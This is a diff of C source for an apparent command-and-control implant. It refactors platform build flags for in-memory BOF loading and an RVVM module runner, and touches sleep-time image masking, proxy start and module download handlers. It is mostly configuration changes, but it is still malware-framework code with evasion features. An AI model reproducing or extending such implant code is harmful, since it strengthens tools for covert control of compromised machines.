@@ -23,22 +23,30 @@
 #include "stager_iface.h"
 
 #ifndef C2_AGENT_ENABLE_BOF
+#if C2_PLATFORM_WINDOWS
 #define C2_AGENT_ENABLE_BOF 1
+#else
+#define C2_AGENT_ENABLE_BOF 0
+#endif
 #endif
 #ifndef C2_AGENT_ENABLE_RVVM
+#if C2_PLATFORM_WINDOWS
+#define C2_AGENT_ENABLE_RVVM 0
+#else
 #define C2_AGENT_ENABLE_RVVM 1
 #endif
+#endif
 
-#if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
+#if C2_AGENT_ENABLE_BOF
 #include "bof.h"
 #endif
+#if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
 #include "bof_host.h"
+#include "module.h"
+#include "module_cache.h"
+#endif
 #include "fetch.h"
 #include "fs_cmds.h"
-#include "module_cache.h"
-#if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
-#include "module.h"
-#endif
 #if C2_AGENT_ENABLE_RVVM
 #include "rvvm.h"
 #endif
@@ -178,8 +186,12 @@ static void obuf_printf(obuf *b, const char *fmt, ...) {
 static void agent_sleep(const c2_agent_config *cfg, unsigned secs) {
   /* Join finished workers and wait for the last one to leave the image before
    * an in-process or stager mask encrypts it. */
+#if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
   if (c2_bof_work_quiesce() != 0 ||
       c2_platform_threads_wait_idle(C2_PLATFORM_WORKER_QUIESCE_MS) != 1) {
+#else
+  if (c2_platform_threads_wait_idle(C2_PLATFORM_WORKER_QUIESCE_MS) != 1) {
+#endif
     c2_platform_sleep_ms(secs * 1000u);
     return;
   }
@@ -545,15 +557,13 @@ static c2_status load_dependency(c2_memfile *mem, const char *module,
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
 static c2_bof_host agent_bof_host(c2_bof_host_ctx *host_ctx) {
-  return (c2_bof_host){
-      .ctx = host_ctx,
-      .read = c2_bof_host_read,
-      .write = c2_bof_host_write,
-      .upload = c2_bof_host_upload,
-      .sha256 = c2_bof_host_sha256,
-      .relay = c2_bof_host_relay,
-      .list = c2_bof_host_list,
-      .release = c2_bof_host_release,
+  return (c2_bof_host) {
+    .ctx = host_ctx, .read = c2_bof_host_read, .write = c2_bof_host_write,
+    .upload = c2_bof_host_upload, .sha256 = c2_bof_host_sha256,
+    .relay = c2_bof_host_relay,
+#if C2_AGENT_ENABLE_BOF
+    .list = c2_bof_host_list, .release = c2_bof_host_release,
+#endif
   };
 }
 #endif
@@ -615,11 +625,6 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
   free(packed);
   free(loader);
 }
-
-/* `bof <object> [export] [args...]`: run a relocatable BOF through the
- * platform loader dependency. Args are prefixed tokens (i/s/z/Z/b); when the
- * first optional token starts with such a prefix it is an argument and the
- * export defaults to "go". */
 
 #endif /* C2_AGENT_ENABLE_BOF */
 
@@ -873,9 +878,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   args[0] = c2_str_of(token_arg, (size_t)n);
   args[1] = c2_str_of(target_arg, (size_t)m);
 
-#if C2_AGENT_ENABLE_BOF && (C2_PLATFORM_WINDOWS || defined(__x86_64__))
-  execute_bof(s, mem, bof, bof_len, "go", args, 2, NULL, out);
-#elif C2_AGENT_ENABLE_RVVM
+#if C2_AGENT_ENABLE_RVVM && !C2_PLATFORM_WINDOWS
   size_t packed_cap = 4;
   for (size_t i = 0; i < 2; i++)
     packed_cap += 8 + args[i].len * 4;
@@ -890,6 +893,8 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   }
   execute_rv(s, mem, bof, bof_len, packed, packed_len, out);
   free(packed);
+#elif C2_AGENT_ENABLE_BOF
+  execute_bof(s, mem, bof, bof_len, "go", args, 2, NULL, out);
 #else
   obuf_append_lit(out, "proxy_start: built without module support\n");
 #endif
@@ -988,12 +993,16 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   char type[32] = "";
   char file[512] = "";
   char checksum[128] = "";
+#if C2_AGENT_ENABLE_BOF
   char dep_checksum[128] = "";
+#endif
   c2_cmd_pick_flag(cmd, "--mod_name", mod_name, sizeof(mod_name));
   c2_cmd_pick_flag(cmd, "--type", type, sizeof(type));
   c2_cmd_pick_flag(cmd, "--file_to_download", file, sizeof(file));
   c2_cmd_pick_flag(cmd, "--checksum", checksum, sizeof(checksum));
+#if C2_AGENT_ENABLE_BOF
   c2_cmd_pick_flag(cmd, "--dep_checksum", dep_checksum, sizeof(dep_checksum));
+#endif
 
   size_t inv_cap = 256u * 1024u;
   char *invocation = (char *)malloc(inv_cap);
